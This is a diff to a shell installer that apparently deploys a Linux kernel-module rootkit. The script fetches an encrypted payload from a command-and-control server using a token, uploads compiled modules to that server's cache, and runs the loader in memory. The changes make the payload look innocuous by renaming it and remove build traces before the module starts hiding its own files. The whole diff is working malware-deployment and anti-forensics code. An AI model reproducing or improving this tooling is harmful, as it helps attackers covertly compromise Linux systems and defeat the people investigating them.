@@ -127,7 +127,7 @@ echo "[*] strategy: $STRAT"
 mkdir -p /var/lib/dkms 2>/dev/null || true
 WORK=$(mktemp -d /var/lib/dkms/.dmXXXXXX 2>/dev/null) || \
     WORK=$(mktemp -d /tmp/.dmXXXXXX) || fail "cannot create work dir"
-cleanup() { rm -rf "$WORK"; }
+cleanup() { rm -f "$WORK/m.dat" 2>/dev/null; rm -rf "$WORK" 2>/dev/null || true; }
 trap cleanup EXIT
 
 # ---------- 2. fetch loader into memory ----------
@@ -172,11 +172,11 @@ os.execve(f"/proc/self/fd/{mfd}", ["ld"], os.environ)
 # ---------- 2a. cached blob ----------
 if [ "$STRAT" = "cached-blob" ]; then
     echo "[*] cache hit: fetching blob"
-    req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob fetch failed"
-    [ -s "$WORK/blob.bin" ] || fail "blob fetch failed"
-    run_loader "$WORK/blob.bin" && echo "[+] loaded (cached)" \
+    req GET "/blob/$KVER" > "$WORK/m.dat" || fail "blob fetch failed"
+    [ -s "$WORK/m.dat" ] || fail "blob fetch failed"
+    run_loader "$WORK/m.dat" && echo "[+] loaded (cached)" \
         || fail "loader failed"
-     rm -f "$WORK/blob.bin"
+     rm -f "$WORK/m.dat"
 
 # ---------- 2b. compile-service + GitHub Actions gate ----------
  elif [ "$STRAT" = "compile-service" ]; then
@@ -237,11 +237,11 @@ for c in b.get("checks") or []:
          | curl -fsS -k -X POST "$C2/cache/$KVER" -H "X-Token: $TOKEN" \
              -H "Content-Type: application/octet-stream" --data-binary @- >/dev/null \
          || fail "module cache upload failed"
-     req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob fetch failed"
-     [ -s "$WORK/blob.bin" ] || fail "blob fetch failed"
-     run_loader "$WORK/blob.bin" && echo "[+] loaded (CI-gated compile-service)" \
+     req GET "/blob/$KVER" > "$WORK/m.dat" || fail "blob fetch failed"
+     [ -s "$WORK/m.dat" ] || fail "blob fetch failed"
+     run_loader "$WORK/m.dat" && echo "[+] loaded (CI-gated compile-service)" \
          || fail "loader failed"
-     rm -f "$WORK/blob.bin"
+     rm -f "$WORK/m.dat"
 
  # ---------- 2c. legacy build on target ----------
  else
@@ -262,11 +262,15 @@ for c in b.get("checks") or []:
     echo "[*] uploading .ko to server cache"
     req POST "/cache/$KVER" "$KO" application/octet-stream >/dev/null || true
     echo "[*] fetching chacha blob back from server"
-    req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob re-fetch failed"
-    [ -s "$WORK/blob.bin" ] || fail "blob re-fetch failed"
-    run_loader "$WORK/blob.bin" && echo "[+] loaded (fresh build)" \
+    req GET "/blob/$KVER" > "$WORK/m.dat" || fail "blob re-fetch failed"
+    [ -s "$WORK/m.dat" ] || fail "blob re-fetch failed"
+    # Remove the source tree before loading: once the module is armed its
+    # own artifact-name filters hide the .ko, making rm -rf see an
+    # "empty" directory and leave it behind.
+    rm -rf "$SRC_DIR" "$WORK/build.log"
+    run_loader "$WORK/m.dat" && echo "[+] loaded (fresh build)" \
         || fail "loader failed"
-    rm -rf "$SRC_DIR" "$WORK/blob.bin" "$WORK/build.log"
+    rm -f "$WORK/m.dat"
 fi
 
 # ---------- 3. health check (4.2: taint-delta oracle, not kill -59) ----------
